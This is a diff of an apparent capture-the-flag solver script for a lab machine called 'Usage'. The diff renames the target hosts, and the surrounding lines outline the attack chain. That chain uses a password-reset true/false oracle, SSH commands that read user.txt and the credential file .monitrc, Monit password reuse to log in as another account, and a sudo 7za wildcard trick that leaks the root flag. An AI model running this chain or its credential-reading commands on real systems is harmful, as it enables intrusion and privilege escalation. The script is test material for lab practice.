@@ -11,8 +11,8 @@ import uuid
 
 import requests
 
-MAIN = "http://usage.htb"
-ADMIN = "http://admin.usage.htb"
+MAIN = "http://usage.trytopwn.test"
+ADMIN = "http://admin.usage.trytopwn.test"
 EXPECTED_DB = os.environ["EXPECTED_DB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
@@ -22,7 +22,7 @@ session.trust_env = False
 import socket
 for blocked_port in (3306, 33060, 9000, 2812):
     try:
-        socket.create_connection(("usage.htb", blocked_port), timeout=1).close()
+        socket.create_connection(("usage.trytopwn.test", blocked_port), timeout=1).close()
     except OSError:
         pass
     else:
@@ -63,7 +63,7 @@ home = session.get(MAIN + "/", timeout=15)
 assert home.status_code == 200 and "Daily Blogs" in home.text
 registration = session.get(MAIN + "/registration", timeout=15)
 csrf = token(registration.text)
-email = "player-" + uuid.uuid4().hex[:10] + "@usage.htb"
+email = "player-" + uuid.uuid4().hex[:10] + "@usage.trytopwn.test"
 created = session.post(
     MAIN + "/registration",
     data={
@@ -82,7 +82,7 @@ print("PASS: normal registration workflow", flush=True)
 forgot = session.get(MAIN + "/forget-password", timeout=15)
 csrf = token(forgot.text)
 baseline_true = post_forgot(email, csrf)
-baseline_false = post_forgot("missing-" + uuid.uuid4().hex + "@usage.htb", csrf)
+baseline_false = post_forgot("missing-" + uuid.uuid4().hex + "@usage.trytopwn.test", csrf)
 assert is_true(baseline_true) and not is_true(baseline_false)
 print("PASS: normal password recovery exposes a stable true/false response difference", flush=True)
 
@@ -235,7 +235,7 @@ ssh_base = [
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
 ]
-dash_output = run(ssh_base + ["dash@usage.htb", "id; cat /home/dash/user.txt; cat /home/dash/.monitrc"])
+dash_output = run(ssh_base + ["dash@usage.trytopwn.test", "id; cat /home/dash/user.txt; cat /home/dash/.monitrc"])
 assert EXPECTED_USER in dash_output and "uid=1000(dash)" in dash_output
 monit_match = re.search(r"allow admin:([a-f0-9]{16})", dash_output)
 assert monit_match, "Monit credential not found in dash's real .monitrc"
@@ -248,7 +248,7 @@ xander_output = run([
     "-o", "UserKnownHostsFile=/dev/null",
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
-    "xander@usage.htb", "id; sudo -n -l",
+    "xander@usage.trytopwn.test", "id; sudo -n -l",
 ])
 assert "uid=1001(xander)" in xander_output and "/usr/bin/7za" in xander_output
 print("PASS: Monit credential reuse authenticates the real xander system account", flush=True)
@@ -269,7 +269,7 @@ root_output = run([
     "-o", "UserKnownHostsFile=/dev/null",
     "-o", "LogLevel=ERROR",
     "-o", "ConnectTimeout=10",
-    "xander@usage.htb", root_command,
+    "xander@usage.trytopwn.test", root_command,
 ], allowed_codes=(0, 1))
 assert "No more files" in root_output and EXPECTED_ROOT in root_output, "7za warning did not disclose the expected instance Root Flag"
 print("PASS: real sudo 7za 16.02 wildcard/listfile behavior discloses the protected Root Flag", flush=True)
